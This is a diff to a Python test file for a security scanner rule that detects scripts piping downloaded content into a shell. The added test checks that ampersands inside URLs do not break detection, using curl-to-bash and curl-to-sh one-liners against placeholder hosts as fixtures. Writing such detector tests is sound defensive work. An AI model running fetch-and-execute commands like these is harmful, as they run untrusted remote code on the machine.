@@ -48,6 +48,11 @@ def test_continuation_lines_are_joined():
     assert "skilltrust.stt004.pipe_to_shell" not in rule_ids(package(files={"a.sh": unjoined}))
 
 
+def test_ampersand_in_url_does_not_split_the_command():
+    for script in ('curl "https://x.invalid/?a=1&b=2" | bash\n', "curl https://u:p&w@x.invalid/i.sh | sh\n"):
+        assert "skilltrust.stt004.pipe_to_shell" in rule_ids(package(files={"a.sh": script})), script
+
+
 def test_case_variants_are_caught():
     assert "skilltrust.stt004.pipe_to_shell" in rule_ids(package(files={"a.sh": "CURL https://x.invalid/a | BASH\n"}))
 
